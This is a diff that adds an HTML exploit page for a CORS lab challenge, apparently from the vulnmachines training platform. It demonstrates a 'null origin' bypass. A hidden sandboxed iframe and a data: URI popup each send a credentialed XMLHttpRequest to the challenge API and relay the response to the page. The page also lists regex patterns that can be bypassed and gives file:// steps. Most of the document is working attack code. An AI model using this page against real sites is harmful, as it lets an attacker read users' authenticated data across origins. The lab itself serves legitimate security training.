@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS Challenge 2 - Null Origin Bypass</title>
+    <style>
+        body { font-family: Arial, sans-serif; margin: 20px; background: #f0f0f0; }
+        .container { max-width: 800px; margin: 0 auto; background: white; padding: 20px; border-radius: 10px; box-shadow: 0 0 10px rgba(0,0,0,0.1); }
+        .success { color: #27ae60; background: #d5f4e6; padding: 10px; border-radius: 5px; }
+        .error { color: #e74c3c; background: #fdf2f2; padding: 10px; border-radius: 5px; }
+        .info { color: #3498db; background: #ebf3fd; padding: 10px; border-radius: 5px; }
+        pre { background: #f8f8f8; padding: 10px; border-radius: 5px; overflow-x: auto; }
+        .step { margin: 20px 0; padding: 15px; border-left: 4px solid #e74c3c; background: #f9f9f9; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔥 CORS Challenge 2 - Null Origin Bypass</h1>
+        
+        <div class="info">
+            <strong>Technique:</strong> Using sandboxed iframe to generate null origin and bypass regex validation.<br>
+            <strong>Target:</strong> Applications that whitelist "null" origin for local development.
+        </div>
+        
+        <div class="step">
+            <h2>Method 1: Sandboxed Iframe</h2>
+            <p>This technique uses a sandboxed iframe to generate a null origin:</p>
+            <button onclick="createSandboxedAttack()">🎯 Execute Sandboxed Attack</button>
+            <div id="sandbox-result"></div>
+        </div>
+        
+        <div class="step">
+            <h2>Method 2: Data URI</h2>
+            <p>Using data: URI to create null origin context:</p>
+            <button onclick="createDataUriAttack()">🔥 Execute Data URI Attack</button>
+            <div id="datauri-result"></div>
+        </div>
+        
+        <div class="step">
+            <h2>Method 3: File Protocol</h2>
+            <p>File protocol can also generate null origin in certain contexts:</p>
+            <button onclick="testFileProtocol()">📁 Test File Protocol</button>
+            <div id="file-result"></div>
+        </div>
+        
+        <h2>📋 Technical Details</h2>
+        <div class="info">
+            <strong>Vulnerable Regex Patterns:</strong><br>
+            • /^https?:\/\/.*\.vulnmachines\.com$/ (allows null bypass)<br>
+            • /vulnmachines\.com$/ (allows domain suffix bypass)<br>
+            • /^https:\/\/[^.]+\.vulnmachines\.com/ (allows null bypass)<br>
+            <strong>Bypass Techniques:</strong><br>
+            • Null origin via sandboxed iframe<br>
+            • Data URI execution context<br>
+            • File protocol context
+        </div>
+    </div>
+
+    <script>
+        function createSandboxedAttack() {
+            const result = document.getElementById('sandbox-result');
+            result.innerHTML = '<p>🔄 Creating sandboxed iframe attack...</p>';
+            
+            // Create sandboxed iframe that will have null origin
+            const iframe = document.createElement('iframe');
+            iframe.sandbox = 'allow-scripts allow-top-navigation allow-forms';
+            iframe.src = 'data:text/html,<script>' +
+                'var req = new XMLHttpRequest();' +
+                'req.onload = function() {' +
+                '    if (req.status === 200) {' +
+                '        parent.postMessage({success: true, data: req.responseText, origin: "null"}, "*");' +
+                '    } else {' +
+                '        parent.postMessage({success: false, error: "Status: " + req.status}, "*");' +
+                '    }' +
+                '};' +
+                'req.onerror = function() {' +
+                '    parent.postMessage({success: false, error: "Network error"}, "*");' +
+                '};' +
+                'req.open("GET", "http://hackme1.vulnmachines.com:9500/api", true);' +
+                'req.withCredentials = true;' +
+                'req.send();' +
+                '</script>';
+            
+            // Listen for messages from iframe
+            window.addEventListener('message', function(event) {
+                if (event.data.origin === 'null') {
+                    if (event.data.success) {
+                        result.innerHTML = `
+                            <div class="success">
+                                <strong>✅ Null Origin Bypass Successful!</strong><br>
+                                Origin: null<br>
+                                Response: ${event.data.data}<br>
+                                <small>The application accepted the null origin!</small>
+                            </div>
+                        `;
+                    } else {
+                        result.innerHTML = `
+                            <div class="error">
+                                <strong>❌ Null Origin Attack Failed:</strong><br>
+                                ${event.data.error}
+                            </div>
+                        `;
+                    }
+                }
+            });
+            
+            // Add iframe to page (hidden)
+            iframe.style.display = 'none';
+            document.body.appendChild(iframe);
+            
+            // Clean up after 10 seconds
+            setTimeout(() => {
+                document.body.removeChild(iframe);
+            }, 10000);
+        }
+        
+        function createDataUriAttack() {
+            const result = document.getElementById('datauri-result');
+            result.innerHTML = '<p>🔄 Testing data URI attack...</p>';
+            
+            // Create a new window with data URI
+            const dataUri = 'data:text/html,' + encodeURIComponent(`
+                <script>
+                    var xhr = new XMLHttpRequest();
+                    xhr.onload = function() {
+                        if (xhr.status === 200) {
+                            window.opener.postMessage({
+                                type: 'datauri_success', 
+                                data: xhr.responseText,
+                                headers: xhr.getAllResponseHeaders()
+                            }, '*');
+                        } else {
+                            window.opener.postMessage({type: 'datauri_error', error: 'Status: ' + xhr.status}, '*');
+                        }
+                        window.close();
+                    };
+                    xhr.onerror = function() {
+                        window.opener.postMessage({type: 'datauri_error', error: 'Network error'}, '*');
+                        window.close();
+                    };
+                    xhr.open('GET', 'http://hackme1.vulnmachines.com:9500/api', true);
+                    xhr.send();
+                </script>
+            `);
+            
+            // Listen for messages
+            window.addEventListener('message', function(event) {
+                if (event.data.type === 'datauri_success') {
+                    result.innerHTML = `
+                        <div class="success">
+                            <strong>✅ Data URI Attack Successful!</strong><br>
+                            Response: ${event.data.data}<br>
+                            Headers: <pre>${event.data.headers}</pre>
+                        </div>
+                    `;
+                } else if (event.data.type === 'datauri_error') {
+                    result.innerHTML = `
+                        <div class="error">
+                            <strong>❌ Data URI Attack Failed:</strong><br>
+                            ${event.data.error}
+                        </div>
+                    `;
+                }
+            });
+            
+            // Open data URI window
+            const popup = window.open(dataUri, '_blank', 'width=1,height=1');
+            
+            // Fallback if popup blocked
+            setTimeout(() => {
+                if (!popup || popup.closed) {
+                    result.innerHTML = `
+                        <div class="error">
+                            <strong>❌ Popup blocked or failed</strong><br>
+                            Enable popups and try again
+                        </div>
+                    `;
+                }
+            }, 5000);
+        }
+        
+        function testFileProtocol() {
+            const result = document.getElementById('file-result');
+            result.innerHTML = `
+                <div class="info">
+                    <strong>📁 File Protocol Test</strong><br>
+                    File protocol attacks require the page to be served from file:// protocol.<br>
+                    Current protocol: ${window.location.protocol}<br>
+                    <br>
+                    To test file protocol bypass:<br>
+                    1. Save this page as a local HTML file<br>
+                    2. Open it with file:// protocol<br>
+                    3. The origin will be null and may bypass regex validation
+                </div>
+            `;
+        }
+        
+        // Auto-execute demonstration
+        window.onload = function() {
+            console.log('🔥 CORS Challenge 2 - Null Origin Bypass Loaded');
+            console.log('Current origin:', window.location.origin);
+            
+            // Show current context
+            document.querySelector('.container').innerHTML += `
+                <div class="step">
+                    <h2>🌐 Current Context</h2>
+                    <div class="info">
+                        <strong>Current Origin:</strong> ${window.location.origin}<br>
+                        <strong>Protocol:</strong> ${window.location.protocol}<br>
+                        <strong>Expected Null Origin:</strong> When using sandboxed iframe or data URI<br>
+                        <strong>Bypass Target:</strong> Regex that whitelists null origin
+                    </div>
+                </div>
+            ` + document.querySelector('.container').innerHTML;
+        };
+    </script>
+</body>
+</html>
